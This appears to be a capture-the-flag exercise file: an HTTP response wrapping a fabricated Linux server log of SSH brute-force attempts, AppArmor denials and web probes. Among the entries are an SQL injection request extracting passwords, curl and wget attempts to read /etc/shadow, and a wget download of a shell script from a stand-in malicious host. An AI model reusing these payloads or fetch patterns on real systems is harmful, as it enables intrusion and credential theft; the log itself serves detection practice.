@@ -1,0 +1,67 @@
+HTTP/2 200 
+date: Wed, 07 May 2025 07:54:59 GMT
+content-type: text/plain; charset=utf-8
+content-length: 6485
+server: cloudflare
+nel: {"report_to":"cf-nel","success_fraction":0.0,"max_age":604800}
+content-disposition: attachment; filename=log4.txt
+last-modified: Sun, 04 May 2025 12:08:03 GMT
+cache-control: no-cache
+etag: "1746360483.1250625-6485-3807711450"
+cross-origin-opener-policy: same-origin-allow-popups
+cf-cache-status: DYNAMIC
+report-to: {"group":"cf-nel","max_age":604800,"endpoints":[{"url":"https://a.nel.cloudflare.com/report/v4?s=z91w6Wwdq3yZBgRKxBxW7JmLZskpyeHe251rYWIr45etL9VXLNWnQScJpU9WWDXX%2BUBuy84WoQqG2UYbw%2BQttpGkfqhDz9kovBNRqsy1RH3oWk0bUZW8YfDM57IPXx6s8BDlbQ%3D%3D"}]}
+set-cookie: session=18192bf9-87ac-41b5-b1d0-c8f7603d98d2.bSHnsrsi8b4qPNNz8adG6ELP7vg; HttpOnly; SameSite=Lax; Path=/ctf
+cf-ray: 93bf270cad8b3df9-SIN
+alt-svc: h3=":443"; ma=86400
+
+2024-04-23T14:05:12Z server1 sshd[1523]: Accepted publickey for alice from 192.168.0.5 port 58922 ssh2: RSA SHA256:AbCdEfGhIjKlMnOpQrStUvWxYz1234567890
+2024-04-23T14:05:15Z server1 sudo: pam_unix(sudo:session): session opened for user root by alice(uid=0)
+2024-04-23T14:06:01Z server1 kernel: [12345.678901] audit: type=1400 audit(1682251561.123:45): apparmor="DENIED" operation="open" profile="/usr/bin/curl" name="/etc/shadow" pid=1567 comm="curl" requested_mask="r" denied_mask="r" fsuid=1001 ouid=0
+2024-04-23T14:06:03Z server1 curl[1567]: curl: (13) Permission denied reading key from file /etc/shadow
+2024-04-23T14:07:12Z server1 sshd[1579]: Failed password for invalid user guest from 203.0.113.77 port 43122 ssh2
+2024-04-23T14:07:14Z server1 sshd[1579]: Received disconnect from 203.0.113.77 port 43122:11: Bye Bye [preauth]
+2024-04-23T14:07:15Z server1 sshd[1581]: Failed password for root from 203.0.113.77 port 43123 ssh2
+2024-04-23T14:07:18Z server1 sshd[1581]: Failed password for root from 203.0.113.77 port 43124 ssh2
+2024-04-23T14:07:20Z server1 sshd[1583]: Connection closed by 203.0.113.77 port 43125 [preauth]
+2024-04-23T14:08:00Z server1 systemd[1]: Starting Daily apt download activities...
+2024-04-23T14:08:03Z server1 systemd[1]: Started Daily apt download activities.
+2024-04-23T14:09:45Z server1 kernel: [12367.891011] audit: type=1400 audit(1682251785.456:67): apparmor="DENIED" operation="write" profile="/usr/sbin/apache2" name="/var/www/html/config.php.bak" pid=1789 comm="apache2" requested_mask="w" denied_mask="w" fsuid=33 ouid=1001
+2024-04-23T14:09:47Z server1 apache2[1789]: AH00128: Permission denied: /var/www/html/config.php.bak pcfg_openfile: unable to open file
+2024-04-23T14:10:22Z server1 apache2[1793]: [client 198.51.100.101] GET /index.php?id=1%20UNION%20SELECT%20password%20FROM%20users%20-- HTTP/1.1" 500 522 "-" "Mozilla/5.0 (X11; Linux x86_64)"
+2024-04-23T14:10:45Z server1 kernel: [12378.910111] audit: type=1400 audit(1682251845.789:78): apparmor="DENIED" operation="open" profile="/usr/sbin/apache2" name="/etc/passwd" pid=1795 comm="apache2" requested_mask="r" denied_mask="r" fsuid=33 ouid=0
+2024-04-23T14:11:10Z server1 sshd[1801]: Accepted password for bob from 192.168.0.7 port 55001 ssh2
+2024-04-23T14:11:15Z server1 sudo: pam_unix(sudo:session): session opened for user root by bob(uid=0)
+2024-04-23T14:11:16Z server1 sudo: bob : TTY=pts/7 ; PWD=/home/bob ; USER=root ; COMMAND=/bin/systemctl restart apache2
+2024-04-23T14:11:20Z server1 sudo: pam_unix(sudo:session): session closed for user root
+2024-04-23T14:12:05Z server1 sshd[1815]: Failed password for invalid user test from 198.51.100.22 port 62005 ssh2
+2024-04-23T14:12:08Z server1 sshd[1815]: Failed password for invalid user test from 198.51.100.22 port 62006 ssh2
+2024-04-23T14:12:11Z server1 sshd[1815]: Failed password for invalid user test from 198.51.100.22 port 62007 ssh2
+2024-04-23T14:12:15Z server1 sshd[1815]: Received disconnect from 198.51.100.22 port 62007:11: Bye Bye [preauth]
+2024-04-23T14:13:00Z server1 kernel: [12400.123456] audit: type=1400 audit(1682251980.456:89): apparmor="DENIED" operation="open" profile="/usr/sbin/apache2" name="/var/www/html/.env" pid=1850 comm="apache2" requested_mask="r" denied_mask="r" fsuid=33 ouid=1001
+2024-04-23T14:13:05Z server1 apache2[1850]: AH00128: File does not exist: /var/www/html/.env
+2024-04-23T14:14:30Z server1 kernel: [12490.789123] audit: type=1400 audit(1682252070.789:100): apparmor="DENIED" operation="write" profile="/usr/bin/curl" name="/tmp/malicious.txt" pid=1900 comm="curl" requested_mask="w" denied_mask="w" fsuid=1002 ouid=1002
+2024-04-23T14:14:33Z server1 curl[1900]: curl: (13) Permission denied: '/tmp/malicious.txt'
+2024-04-23T14:15:45Z server1 sshd[1921]: Accepted publickey for alice from 192.168.0.5 port 59123 ssh2: RSA SHA256:ZyXwVuTsRqPoNmLkJiHgFeDcBa9876543210
+2024-04-23T14:15:50Z server1 sshd[1921]: pam_unix(sshd:session): session opened for user alice by (uid=0)
+2024-04-23T14:16:10Z server1 sudo: pam_unix(sudo:session): session opened for user root by alice(uid=0)
+2024-04-23T14:16:15Z server1 sudo: alice : TTY=pts/8 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/cat /etc/passwd
+2024-04-23T14:16:18Z server1 sudo: pam_unix(sudo:session): session closed for user root
+2024-04-23T14:17:40Z server1 fail2ban.actions[2050]: NOTICE [sshd] Ban 203.0.113.77
+2024-04-23T14:17:41Z server1 fail2ban.actions[2050]: NOTICE [sshd] Unban 203.0.113.77
+2024-04-23T14:18:30Z server1 kernel: [12570.456789] audit: type=1400 audit(1682252310.123:110): apparmor="DENIED" operation="open" profile="/usr/sbin/apache2" name="/var/www/html/secret.txt" pid=2001 comm="apache2" requested_mask="r" denied_mask="r" fsuid=33 ouid=1001
+2024-04-23T14:18:33Z server1 apache2[2001]: AH00128: File does not exist: /var/www/html/secret.txt
+2024-04-23T14:19:55Z server1 apache2[2010]: [client 198.51.100.101] GET /admin.php HTTP/1.1" 403 721 "-" "Mozilla/5.0 (X11; Linux x86_64)"
+2024-04-23T14:20:10Z server1 kernel: [12590.123456] audit: type=1100 audit(1682252410.456:120): pid=2010 uid=33 auid=4294967295 ses=4294967295 subj=unconfined_u:system_r:httpd_t:s0-s0:c0.c1023 msg='op=access requested_mask=x exe="/usr/sbin/apache2" hostname=? addr=198.51.100.101 terminal=? res=fail'
+2024-04-23T14:21:20Z server1 sshd[2100]: Failed password for root from 198.51.100.22 port 62345 ssh2
+2024-04-23T14:21:23Z server1 sshd[2100]: Failed password for root from 198.51.100.22 port 62346 ssh2
+2024-04-23T14:21:26Z server1 sshd[2100]: Failed password for root from 198.51.100.22 port 62347 ssh2
+2024-04-23T14:21:30Z server1 sshd[2100]: Received disconnect from 198.51.100.22 port 62347:11: Bye Bye [preauth]
+2024-04-23T14:22:01Z server1 kernel: [12630.654321] audit: type=1400 audit(1682252521.789:130): apparmor="DENIED" operation="open" profile="/usr/bin/wget" name="/etc/shadow" pid=2150 comm="wget" requested_mask="r" denied_mask="r" fsuid=1003 ouid=0
+2024-04-23T14:22:04Z server1 wget[2150]: --2024-04-23 14:22:04--  http://malicious.example.com/badfile.sh
+2024-04-23T14:22:06Z server1 wget[2150]: Connecting to malicious.example.com (203.0.113.99):80... connected.
+2024-04-23T14:22:10Z server1 wget[2150]: HTTP request sent, awaiting response... 403 Forbidden
+2024-04-23T14:22:12Z server1 wget[2150]: 2024-04-23 14:22:12 ERROR 403: Forbidden.
+2024-04-23T14:23:45Z server1 systemd[1]: Starting Cleanup of Temporary Directories...
+2024-04-23T14:23:50Z server1 systemd[1]: Started Cleanup of Temporary Directories.
+
